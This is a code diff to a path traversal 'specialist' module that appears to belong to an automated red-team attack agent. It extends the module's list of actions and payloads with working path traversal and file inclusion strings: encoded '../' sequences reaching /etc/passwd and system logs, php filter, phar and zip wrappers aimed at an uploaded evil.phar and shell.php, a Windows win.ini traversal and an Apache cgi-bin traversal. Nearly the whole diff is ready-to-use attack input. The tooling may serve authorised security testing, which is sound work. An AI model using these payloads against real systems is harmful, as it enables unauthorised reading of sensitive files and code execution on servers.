@@ -11,6 +11,7 @@ from __future__ import annotations
 from agents.red_team.specialist_base import (
     SpecialistAgent, AttackContext, SpecialistResult, Payload
 )
+from engine.exploit_taxonomy import get_all_payloads
 
 
 class PathSpecialist(SpecialistAgent):
@@ -19,21 +20,19 @@ class PathSpecialist(SpecialistAgent):
     ATTACK_CLASS = 'path_traversal'
 
     AVAILABLE_ACTIONS = [
-        'direct_traversal',     # ../../../etc/passwd
-        'null_byte_traversal',  # ../../../etc/passwd%00
-        'double_encode',        # %252e%252e%252f
-        'php_filter_wrapper',   # php://filter/convert.base64-encode/resource=
-        'php_input_wrapper',    # php://input (POST body = PHP code)
-        'data_wrapper',         # data://text/plain;base64,
-        'expect_wrapper',       # expect://id
-        'log_poisoning_lfi',    # inject into log, include log file
-        'proc_self_environ',    # /proc/self/environ
-        'absolute_path',        # /etc/passwd directly
-        'truncation_attack',    # long path to truncate extension
-        'probe_depth',          # determine how many ../ needed
+        'direct_traversal', 'null_byte_traversal', 'double_encode',
+        'php_filter_wrapper', 'php_input_wrapper', 'data_wrapper',
+        'expect_wrapper', 'log_poisoning_lfi', 'proc_self_environ',
+        'absolute_path', 'truncation_attack', 'probe_depth',
+        # Extended from taxonomy
+        'unicode_encode', 'phar_deser', 'zip_wrapper',
+        'log_ssh', 'log_mail', 'proc_fd',
+        'iconv_filter', 'rot13_filter',
+        'win_traversal', 'dotdot_stripped_bypass',
+        'apache_cve_traversal',
     ]
 
-    SEED_PAYLOADS = [
+    SEED_PAYLOADS = get_all_payloads('path')[:30] or [
         '../../../etc/passwd', '....//....//....//etc/passwd',
         '../../../etc/passwd%00', '..%2f..%2f..%2fetc/passwd',
         'php://filter/convert.base64-encode/resource=index',
@@ -53,6 +52,18 @@ class PathSpecialist(SpecialistAgent):
         'absolute_path': '/etc/passwd',
         'truncation_attack': '../../../etc/passwd' + '/' * 200,
         'probe_depth': '../../../../../../../../../../etc/passwd',
+        # Extended from taxonomy
+        'unicode_encode': '..%c0%af..%c0%afetc/passwd',
+        'phar_deser': 'phar://uploads/evil.phar/test',
+        'zip_wrapper': 'zip://uploads/evil.zip#shell.php',
+        'log_ssh': '../../../var/log/auth.log',
+        'log_mail': '../../../var/log/mail.log',
+        'proc_fd': '/proc/self/fd/0',
+        'iconv_filter': 'php://filter/convert.iconv.UTF-8.UTF-16/resource=index.php',
+        'rot13_filter': 'php://filter/read=string.rot13/resource=index.php',
+        'win_traversal': '..\\..\\..\\windows\\win.ini',
+        'dotdot_stripped_bypass': '....//....//....//etc/passwd',
+        'apache_cve_traversal': '/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd',
     }
 
     def get_specialist_state_key(self, ctx: AttackContext) -> str:
